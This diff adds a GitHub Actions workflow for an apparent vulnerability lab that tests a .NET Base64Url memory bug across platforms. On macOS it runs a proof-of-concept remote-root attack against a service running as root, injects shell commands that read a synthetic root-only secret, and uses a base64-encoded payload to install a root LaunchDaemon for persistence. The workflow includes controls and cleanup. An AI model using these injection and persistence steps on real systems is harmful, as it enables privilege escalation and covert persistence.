@@ -1,0 +1,378 @@
+name: esc3-009 R3 Base64Url exhaustive-shape, fixed-build and remote-root lab
+run-name: esc3-009 R3 inert Base64Url shapes, fixed build and remote-root service
+on:
+  push:
+    paths:
+      - '.github/workflows/esc3-009-r3.yml'
+      - 'labs/esc3-009/**'
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+env:
+  DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+  DOTNET_NOLOGO: "1"
+
+jobs:
+  arm64:
+    runs-on: macos-latest
+    timeout-minutes: 50
+    env:
+      PERSIST_CMD: 'echo IyEvYmluL3NoCmlkIC11ID4gL3ByaXZhdGUvdmFyL3Jvb3QvZXNjMzAwOS9wZXJzaXN0LXVpZC50eHQKZGF0ZSAtdSA+IC9wcml2YXRlL3Zhci9yb290L2VzYzMwMDkvcGVyc2lzdC1wcm9vZi50eHQKY2F0IC9wcml2YXRlL3Zhci9yb290L2VzYzMwMDkvcm9vdC1zZWNyZXQudHh0ID4+IC9wcml2YXRlL3Zhci9yb290L2VzYzMwMDkvcGVyc2lzdC1wcm9vZi50eHQK | base64 -d > /private/var/root/esc3009/persist.sh; chmod 700 /private/var/root/esc3009/persist.sh; echo PD94bWwgdmVyc2lvbj0iMS4wIiBlbmNvZGluZz0iVVRGLTgiPz4KPCFET0NUWVBFIHBsaXN0IFBVQkxJQyAiLS8vQXBwbGUvL0RURCBQTElTVCAxLjAvL0VOIiAiaHR0cDovL3d3dy5hcHBsZS5jb20vRFREcy9Qcm9wZXJ0eUxpc3QtMS4wLmR0ZCI+CjxwbGlzdCB2ZXJzaW9uPSIxLjAiPgo8ZGljdD4KICA8a2V5PkxhYmVsPC9rZXk+PHN0cmluZz5kZXYuZXNjMzAwOS5wZXJzaXN0PC9zdHJpbmc+CiAgPGtleT5Qcm9ncmFtQXJndW1lbnRzPC9rZXk+PGFycmF5PjxzdHJpbmc+L2Jpbi9zaDwvc3RyaW5nPjxzdHJpbmc+L3ByaXZhdGUvdmFyL3Jvb3QvZXNjMzAwOS9wZXJzaXN0LnNoPC9zdHJpbmc+PC9hcnJheT4KICA8a2V5PlJ1bkF0TG9hZDwva2V5Pjx0cnVlLz4KICA8a2V5PlN0YXJ0SW50ZXJ2YWw8L2tleT48aW50ZWdlcj4xMDwvaW50ZWdlcj4KPC9kaWN0Pgo8L3BsaXN0Pgo= | base64 -d > /Library/LaunchDaemons/dev.esc3009.persist.plist; chmod 644 /Library/LaunchDaemons/dev.esc3009.persist.plist; launchctl bootstrap system /Library/LaunchDaemons/dev.esc3009.persist.plist 2>/dev/null || true'
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Host, arch and sudo probe
+        run: |
+          set -x
+          uname -a
+          sw_vers
+          arch
+          id
+          sudo -n true && echo SUDO_NOPASSWD_OK || echo SUDO_NOPASSWD_NO
+
+      - name: Install pinned SDKs and post-fix daily
+        run: |
+          set -euxo pipefail
+          curl -sSL https://dot.net/v1/dotnet-install.sh -o /tmp/dotnet-install-esc3009.sh
+          bash /tmp/dotnet-install-esc3009.sh --version 11.0.101 --install-dir "$HOME/.dotnet-1101"
+          bash /tmp/dotnet-install-esc3009.sh --version 10.0.405 --install-dir "$HOME/.dotnet-1005"
+          bash /tmp/dotnet-install-esc3009.sh --channel 12.0 --quality daily --install-dir "$HOME/.dotnet-daily12"
+          "$HOME/.dotnet-1101/dotnet" --list-runtimes
+          "$HOME/.dotnet-1005/dotnet" --list-runtimes
+          "$HOME/.dotnet-daily12/dotnet" --list-runtimes
+
+      - name: Build R3 lab
+        run: |
+          set -euxo pipefail
+          "$HOME/.dotnet-1101/dotnet" build labs/esc3-009/lab.csproj -c Release
+          ls -l labs/esc3-009/bin/Release/net11.0/lab.dll labs/esc3-009/bin/Release/net10.0/lab.dll
+
+      - name: Canonical one-byte sweep and controls
+        run: |
+          set -uo pipefail
+          mkdir -p /tmp/esc3009
+          for tf in net11.0 net10.0; do
+            case "$tf" in
+              net11.0) D="$HOME/.dotnet-1101/dotnet" ;;
+              net10.0) D="$HOME/.dotnet-1005/dotnet" ;;
+            esac
+            BIN="$GITHUB_WORKSPACE/labs/esc3-009/bin/Release/$tf/lab.dll"
+            "$D" "$BIN" canon > "/tmp/esc3009/canon-$tf.log" 2>&1 || true
+            echo "===== CANON $tf ====="
+            grep -E '^ENV\||^CANON\||^CTRL\|' "/tmp/esc3009/canon-$tf.log" || true
+          done
+
+      - name: Exhaustive shape scan (pinned 11.0.1 and 10.0.16)
+        run: |
+          set -uo pipefail
+          for tf in net11.0 net10.0; do
+            case "$tf" in
+              net11.0) D="$HOME/.dotnet-1101/dotnet" ;;
+              net10.0) D="$HOME/.dotnet-1005/dotnet" ;;
+            esac
+            BIN="$GITHUB_WORKSPACE/labs/esc3-009/bin/Release/$tf/lab.dll"
+            "$D" "$BIN" shapes > "/tmp/esc3009/shapes-$tf.log" 2>&1 || true
+            echo "===== SHAPES $tf ====="
+            grep -E '^ENV\|' "/tmp/esc3009/shapes-$tf.log" || true
+            grep -E '^SHAPESCAN\|' "/tmp/esc3009/shapes-$tf.log" || true
+            echo "OOB_LINES=$(grep -c '^OOB|' "/tmp/esc3009/shapes-$tf.log" || true)"
+            grep '^OOB|' "/tmp/esc3009/shapes-$tf.log" | head -14 || true
+          done
+
+      - name: Post-fix daily shape scan (non-default preview diagnostic)
+        run: |
+          set -uo pipefail
+          BIN="$GITHUB_WORKSPACE/labs/esc3-009/bin/Release/net11.0/lab.dll"
+          DOTNET_ROLL_FORWARD=Major "$HOME/.dotnet-daily12/dotnet" "$BIN" shapes > /tmp/esc3009/shapes-daily12.log 2>&1 || true
+          echo "===== SHAPES daily12 ====="
+          grep -E '^ENV\|' /tmp/esc3009/shapes-daily12.log || true
+          grep -E '^SHAPESCAN\|' /tmp/esc3009/shapes-daily12.log || true
+          echo "OOB_LINES=$(grep -c '^OOB|' /tmp/esc3009/shapes-daily12.log || true)"
+          DOTNET_ROLL_FORWARD=Major "$HOME/.dotnet-daily12/dotnet" "$BIN" canon > /tmp/esc3009/canon-daily12.log 2>&1 || true
+          grep -E '^ENV\|runtime|^CANON\||^CTRL\|' /tmp/esc3009/canon-daily12.log || true
+
+      - name: Pointer low-bit stability across fresh server-probe processes
+        run: |
+          set -uo pipefail
+          BIN="$GITHUB_WORKSPACE/labs/esc3-009/bin/Release/net11.0/lab.dll"
+          D="$HOME/.dotnet-1101/dotnet"
+          : > /tmp/esc3009/sprobe.log
+          for i in $(seq 1 20); do
+            "$D" "$BIN" serve 18909 probe 2>/dev/null | grep '^SPROBE' >> /tmp/esc3009/sprobe.log || true
+          done
+          echo "===== SERVEPROBE net11.0 ====="
+          head -3 /tmp/esc3009/sprobe.log
+          python3 - <<'PY'
+          import re
+          rows=[l for l in open('/tmp/esc3009/sprobe.log') if l.startswith('SPROBE')]
+          low8=set(); low16=set(); safe8=set(); hi=set()
+          for l in rows:
+              s=int(re.search(r'safe=0x([0-9A-F]+)',l).group(1),16)
+              p=int(re.search(r'priv=0x([0-9A-F]+)',l).group(1),16)
+              low8.add(p&0xff); low16.add(p&0xffff); safe8.add(s&0xff); hi.add(s>>16)
+          print(f'SERVEPROBE|runs={len(rows)}|distinct_privLow8={len(low8)}|distinct_privLow16={len(low16)}|distinct_safeLow8={len(safe8)}|distinct_safeHi16={len(hi)}|privLow8={[hex(x) for x in sorted(low8)]}|privLow16={[hex(x) for x in sorted(low16)]}|safeLow8={[hex(x) for x in sorted(safe8)]}')
+          PY
+
+      - name: Prepare synthetic root-only secret
+        run: |
+          set -euxo pipefail
+          sudo mkdir -p /private/var/root/esc3009
+          sudo chmod 700 /private/var/root/esc3009
+          printf 'ROOT-ONLY-SYNTHETIC-SECRET-ESC3-009\n' | sudo tee /private/var/root/esc3009/root-secret.txt >/dev/null
+          sudo chmod 600 /private/var/root/esc3009/root-secret.txt
+          echo "NONROOT_READ_BEFORE_ATTACK:"
+          cat /private/var/root/esc3009/root-secret.txt 2>&1 || true
+
+      - name: Start root token service and run unprivileged remote-root attack and controls
+        run: |
+          set -uo pipefail
+          BIN="$GITHUB_WORKSPACE/labs/esc3-009/bin/Release/net11.0/lab.dll"
+          D="$HOME/.dotnet-1101/dotnet"
+          PV=$(grep -o 'privLow=0x[0-9A-F]*' /tmp/esc3009/sprobe.log | head -1 | sed 's/privLow=0x//')
+          SV=$(grep -o 'safeLow=0x[0-9A-F]*' /tmp/esc3009/sprobe.log | head -1 | sed 's/safeLow=0x//')
+          echo "PROBE_PV=$PV PROBE_SV=$SV"
+          sudo -n "$D" "$BIN" serve 18909 > /tmp/esc3009/serve.log 2>&1 &
+          for i in $(seq 1 80); do
+            grep -q '^LISTENING' /tmp/esc3009/serve.log && break
+            sleep 0.5
+          done
+          echo "===== ROOT SERVICE STARTUP ====="
+          grep -E '^SPROBE|^LISTENING|^ENV\|' /tmp/esc3009/serve.log || true
+          SVC_PV=$(grep -o 'privLow=0x[0-9A-F]*' /tmp/esc3009/serve.log | head -1 | sed 's/privLow=0x//')
+          SVC_SV=$(grep -o 'safeLow=0x[0-9A-F]*' /tmp/esc3009/serve.log | head -1 | sed 's/safeLow=0x//')
+          echo "SERVICE_PRIV_LOW_MATCH=$([ "$SVC_PV" = "$PV" ] && echo yes || echo no) SERVICE_SAFE_LOW_MATCH=$([ "$SVC_SV" = "$SV" ] && echo yes || echo no)"
+          echo "CLIENT_UID=$(id -u) CLIENT_USER=$(whoami)"
+          ATTACK_OK=0
+          for i in $(seq 1 20); do
+            ESC3_CMD="printf 'TRIAL-$i\n' >> /private/var/root/esc3009/attack-proof.txt; id -u >> /private/var/root/esc3009/attack-proof.txt; cat /private/var/root/esc3009/root-secret.txt >> /private/var/root/esc3009/attack-proof.txt" \
+              "$D" "$BIN" client 18909 value "$PV" > "/tmp/esc3009/client-attack-$i.log" 2>&1 || true
+            grep -qF 'resp=RESULT|ret=42' "/tmp/esc3009/client-attack-$i.log" && ATTACK_OK=$((ATTACK_OK+1))
+          done
+          echo "ATTACK_RET42=$ATTACK_OK/20"
+          grep -h '^CLIENT|' /tmp/esc3009/client-attack-1.log || true
+          SAFE_OK=0
+          for i in $(seq 1 20); do
+            ESC3_CMD="printf 'SAFE-$i\n' >> /private/var/root/esc3009/safe-proof.txt" \
+              "$D" "$BIN" client 18909 value "$SV" > "/tmp/esc3009/client-safe-$i.log" 2>&1 || true
+            grep -qF 'resp=RESULT|ret=7' "/tmp/esc3009/client-safe-$i.log" && SAFE_OK=$((SAFE_OK+1))
+          done
+          echo "CONTROL_SAFE_RET7=$SAFE_OK/20"
+          SHORT_OK=0
+          for i in $(seq 1 20); do
+            ESC3_CMD="printf 'SHORT-$i\n' >> /private/var/root/esc3009/safe-proof.txt" \
+              "$D" "$BIN" client 18909 short 00 > "/tmp/esc3009/client-short-$i.log" 2>&1 || true
+            grep -qF 'resp=RESULT|ret=7' "/tmp/esc3009/client-short-$i.log" && SHORT_OK=$((SHORT_OK+1))
+          done
+          echo "CONTROL_SHORT_RET7=$SHORT_OK/20"
+          ESC3_CMD="$PERSIST_CMD" "$D" "$BIN" client 18909 value "$PV" > /tmp/esc3009/client-persist.log 2>&1 || true
+          grep '^CLIENT|' /tmp/esc3009/client-persist.log || true
+          echo "PRIV_NATIVE_CALLS=$(grep -c '^PRIV_NATIVE_CALLED' /tmp/esc3009/serve.log || true)"
+          echo "PRIV_NATIVE_SAMPLE:"
+          grep -E '^PRIV_NATIVE_CALLED|^EXEC_OUT' /tmp/esc3009/serve.log | head -12 || true
+          echo "ROOT_ATTACK_PROOF:"
+          sudo cat /private/var/root/esc3009/attack-proof.txt 2>&1 | head -12 || true
+          sudo stat -f '%Su:%Sg %Sp %N' /private/var/root/esc3009/attack-proof.txt 2>&1 || true
+          echo "TRIAL_MARKERS=$(sudo grep -c '^TRIAL-' /private/var/root/esc3009/attack-proof.txt || true)"
+          echo "SECRET_MARKERS=$(sudo grep -c 'ROOT-ONLY-SYNTHETIC-SECRET-ESC3-009' /private/var/root/esc3009/attack-proof.txt || true)"
+          echo "SAFE_PROOF_EXISTS=$(sudo test -e /private/var/root/esc3009/safe-proof.txt && echo yes || echo no)"
+          echo "NONROOT_READ_AFTER_ATTACK:"
+          cat /private/var/root/esc3009/root-secret.txt 2>&1 || true
+          echo "DAEMON_ARTIFACTS:"
+          sudo ls -l /Library/LaunchDaemons/dev.esc3009.persist.plist /private/var/root/esc3009/persist.sh 2>&1 || true
+          ESC3_CMD="true" "$D" "$BIN" client 18909 quit 00 > /tmp/esc3009/client-quit.log 2>&1 || true
+          sleep 2
+          pgrep -fl 'lab.dll serve 18909' || echo SERVER_EXITED
+          sudo pkill -f 'lab.dll serve 18909' 2>/dev/null || true
+          sleep 1
+          echo "PERSIST_PROOF_AFTER_SERVICE_EXIT:"
+          for i in $(seq 1 30); do
+            [ -f /private/var/root/esc3009/persist-proof.txt ] && break
+            sleep 1
+          done
+          sudo cat /private/var/root/esc3009/persist-proof.txt 2>&1 || true
+          sudo stat -f '%Su:%Sg %Sp %N' /private/var/root/esc3009/persist-proof.txt 2>&1 || true
+          echo "PERSIST_RELOAD_AFTER_SERVICE_EXIT:"
+          sudo rm -f /private/var/root/esc3009/persist-proof.txt /private/var/root/esc3009/persist-uid.txt
+          sudo launchctl bootout system/dev.esc3009.persist 2>&1 || true
+          sudo launchctl bootstrap system /Library/LaunchDaemons/dev.esc3009.persist.plist 2>&1 || true
+          sleep 3
+          sudo launchctl kickstart -k system/dev.esc3009.persist 2>&1 || true
+          sleep 3
+          sudo cat /private/var/root/esc3009/persist-proof.txt 2>&1 || true
+          sudo cat /private/var/root/esc3009/persist-uid.txt 2>&1 || true
+          sudo stat -f '%Su:%Sg %Sp %N' /private/var/root/esc3009/persist-proof.txt 2>&1 || true
+
+      - name: Cleanup
+        if: always()
+        run: |
+          set +e
+          sudo launchctl bootout system/dev.esc3009.persist 2>/dev/null
+          sudo rm -f /Library/LaunchDaemons/dev.esc3009.persist.plist
+          sudo rm -rf /private/var/root/esc3009
+          sudo pkill -f 'lab.dll serve 18909' 2>/dev/null
+          rm -rf /tmp/esc3009 /tmp/dotnet-install-esc3009.sh
+          rm -rf "$HOME/.dotnet-1101" "$HOME/.dotnet-1005" "$HOME/.dotnet-daily12"
+          echo cleanup-done
+
+  x64:
+    runs-on: ubuntu-latest
+    timeout-minutes: 40
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Host, arch and AVX probe
+        run: |
+          set -x
+          uname -a
+          arch
+          id
+          grep -m1 -o 'avx2' /proc/cpuinfo || true
+          grep -m1 -o 'avx512vbmi' /proc/cpuinfo || true
+
+      - name: Install pinned SDKs and post-fix daily
+        run: |
+          set -euxo pipefail
+          curl -sSL https://dot.net/v1/dotnet-install.sh -o /tmp/dotnet-install-esc3009.sh
+          bash /tmp/dotnet-install-esc3009.sh --version 11.0.101 --install-dir "$HOME/.dotnet-1101"
+          bash /tmp/dotnet-install-esc3009.sh --version 10.0.405 --install-dir "$HOME/.dotnet-1005"
+          bash /tmp/dotnet-install-esc3009.sh --channel 12.0 --quality daily --install-dir "$HOME/.dotnet-daily12"
+          "$HOME/.dotnet-1101/dotnet" --list-runtimes
+          "$HOME/.dotnet-1005/dotnet" --list-runtimes
+          "$HOME/.dotnet-daily12/dotnet" --list-runtimes
+
+      - name: Build R3 lab
+        run: |
+          set -euxo pipefail
+          "$HOME/.dotnet-1101/dotnet" build labs/esc3-009/lab.csproj -c Release
+          ls -l labs/esc3-009/bin/Release/net11.0/lab.dll labs/esc3-009/bin/Release/net10.0/lab.dll
+
+      - name: Canonical one-byte sweep and controls
+        run: |
+          set -uo pipefail
+          mkdir -p /tmp/esc3009
+          for tf in net11.0 net10.0; do
+            case "$tf" in
+              net11.0) D="$HOME/.dotnet-1101/dotnet" ;;
+              net10.0) D="$HOME/.dotnet-1005/dotnet" ;;
+            esac
+            BIN="$GITHUB_WORKSPACE/labs/esc3-009/bin/Release/$tf/lab.dll"
+            "$D" "$BIN" canon > "/tmp/esc3009/x64-canon-$tf.log" 2>&1 || true
+            echo "===== X64 CANON $tf ====="
+            grep -E '^ENV\||^CANON\||^CTRL\|' "/tmp/esc3009/x64-canon-$tf.log" || true
+          done
+
+      - name: Exhaustive shape scan on x64 hardware
+        run: |
+          set -uo pipefail
+          for tf in net11.0 net10.0; do
+            case "$tf" in
+              net11.0) D="$HOME/.dotnet-1101/dotnet" ;;
+              net10.0) D="$HOME/.dotnet-1005/dotnet" ;;
+            esac
+            BIN="$GITHUB_WORKSPACE/labs/esc3-009/bin/Release/$tf/lab.dll"
+            "$D" "$BIN" shapes > "/tmp/esc3009/x64-shapes-$tf.log" 2>&1 || true
+            echo "===== X64 SHAPES $tf default ====="
+            grep -E '^ENV\|' "/tmp/esc3009/x64-shapes-$tf.log" || true
+            grep -E '^SHAPESCAN\|' "/tmp/esc3009/x64-shapes-$tf.log" || true
+            echo "OOB_LINES=$(grep -c '^OOB|' "/tmp/esc3009/x64-shapes-$tf.log" || true)"
+            grep '^OOB|' "/tmp/esc3009/x64-shapes-$tf.log" | head -14 || true
+          done
+          echo "===== X64 SHAPES net10.0 DOTNET_ReadyToRun=0 (non-default diagnostic) ====="
+          BIN10="$GITHUB_WORKSPACE/labs/esc3-009/bin/Release/net10.0/lab.dll"
+          DOTNET_ReadyToRun=0 "$HOME/.dotnet-1005/dotnet" "$BIN10" shapes > /tmp/esc3009/x64-shapes-net10-r2r0.log 2>&1 || true
+          grep -E '^ENV\|' /tmp/esc3009/x64-shapes-net10-r2r0.log || true
+          grep -E '^SHAPESCAN\|' /tmp/esc3009/x64-shapes-net10-r2r0.log || true
+          echo "OOB_LINES=$(grep -c '^OOB|' /tmp/esc3009/x64-shapes-net10-r2r0.log || true)"
+          grep '^OOB|' /tmp/esc3009/x64-shapes-net10-r2r0.log | head -14 || true
+
+      - name: Post-fix daily shape scan on x64 (non-default preview diagnostic)
+        run: |
+          set -uo pipefail
+          BIN="$GITHUB_WORKSPACE/labs/esc3-009/bin/Release/net11.0/lab.dll"
+          DOTNET_ROLL_FORWARD=Major "$HOME/.dotnet-daily12/dotnet" "$BIN" shapes > /tmp/esc3009/x64-shapes-daily12.log 2>&1 || true
+          echo "===== X64 SHAPES daily12 ====="
+          grep -E '^ENV\|' /tmp/esc3009/x64-shapes-daily12.log || true
+          grep -E '^SHAPESCAN\|' /tmp/esc3009/x64-shapes-daily12.log || true
+          echo "OOB_LINES=$(grep -c '^OOB|' /tmp/esc3009/x64-shapes-daily12.log || true)"
+          DOTNET_ROLL_FORWARD=Major "$HOME/.dotnet-daily12/dotnet" "$BIN" canon > /tmp/esc3009/x64-canon-daily12.log 2>&1 || true
+          grep -E '^ENV\|runtime|^CANON\||^CTRL\|' /tmp/esc3009/x64-canon-daily12.log || true
+
+      - name: Cleanup
+        if: always()
+        run: |
+          set +e
+          rm -rf /tmp/esc3009 /tmp/dotnet-install-esc3009.sh
+          rm -rf "$HOME/.dotnet-1101" "$HOME/.dotnet-1005" "$HOME/.dotnet-daily12"
+          echo cleanup-done
+
+  windows:
+    runs-on: windows-latest
+    timeout-minutes: 35
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Host, arch and AVX probe
+        shell: pwsh
+        run: |
+          $PSVersionTable.PSVersion
+          [System.Runtime.InteropServices.RuntimeInformation]::OSDescription
+          [System.Runtime.InteropServices.RuntimeInformation]::ProcessArchitecture
+          whoami
+          (Get-CimInstance Win32_Processor | Select-Object -First 1 -ExpandProperty Name)
+
+      - name: Install pinned SDKs
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          Invoke-WebRequest -Uri 'https://dot.net/v1/dotnet-install.ps1' -OutFile "$env:TEMP\dotnet-install-esc3009.ps1"
+          & "$env:TEMP\dotnet-install-esc3009.ps1" -Version 11.0.101 -InstallDir "$env:USERPROFILE\.dotnet-1101"
+          & "$env:TEMP\dotnet-install-esc3009.ps1" -Version 10.0.405 -InstallDir "$env:USERPROFILE\.dotnet-1005"
+          & "$env:USERPROFILE\.dotnet-1101\dotnet.exe" --list-runtimes
+          & "$env:USERPROFILE\.dotnet-1005\dotnet.exe" --list-runtimes
+
+      - name: Build R3 lab
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          & "$env:USERPROFILE\.dotnet-1101\dotnet.exe" build labs\esc3-009\lab.csproj -c Release
+          Get-Item labs\esc3-009\bin\Release\net11.0\lab.dll, labs\esc3-009\bin\Release\net10.0\lab.dll | Select-Object FullName, Length
+
+      - name: Windows canonical sweep and shape scan
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $bin11 = Join-Path $env:GITHUB_WORKSPACE 'labs\esc3-009\bin\Release\net11.0\lab.dll'
+          $bin10 = Join-Path $env:GITHUB_WORKSPACE 'labs\esc3-009\bin\Release\net10.0\lab.dll'
+          $d11 = "$env:USERPROFILE\.dotnet-1101\dotnet.exe"
+          $d10 = "$env:USERPROFILE\.dotnet-1005\dotnet.exe"
+          foreach ($p in @(@('net11.0',$d11,$bin11), @('net10.0',$d10,$bin10))) {
+            $tf=$p[0]; $d=$p[1]; $b=$p[2]
+            Write-Output "===== WIN CANON $tf ====="
+            & $d $b canon 2>&1 | Select-String -Pattern '^ENV\|','^CANON\|','^CTRL\|'
+            Write-Output "===== WIN SHAPES $tf ====="
+            $out = & $d $b shapes 2>&1
+            $out | Select-String -Pattern '^ENV\|','^SHAPESCAN\|'
+            $oob = $out | Select-String -Pattern '^OOB\|'
+            Write-Output "OOB_LINES=$($oob.Count)"
+            $oob | Select-Object -First 14
+          }
+          Write-Output "===== WIN SHAPES net10.0 DOTNET_ReadyToRun=0 (non-default diagnostic) ====="
+          $env:DOTNET_ReadyToRun='0'
+          $out0 = & $d10 $bin10 shapes 2>&1
+          $out0 | Select-String -Pattern '^ENV\|','^SHAPESCAN\|'
+          $oob0 = $out0 | Select-String -Pattern '^OOB\|'
+          Write-Output "OOB_LINES_R2R0=$($oob0.Count)"
+          $oob0 | Select-Object -First 14
+          Remove-Item Env:DOTNET_ReadyToRun
+
+      - name: Cleanup
+        if: always()
+        shell: pwsh
+        run: |
+          Remove-Item -Recurse -Force "$env:USERPROFILE\.dotnet-1101","$env:USERPROFILE\.dotnet-1005","$env:TEMP\dotnet-install-esc3009.ps1" -ErrorAction SilentlyContinue
+          Write-Output "cleanup-done"
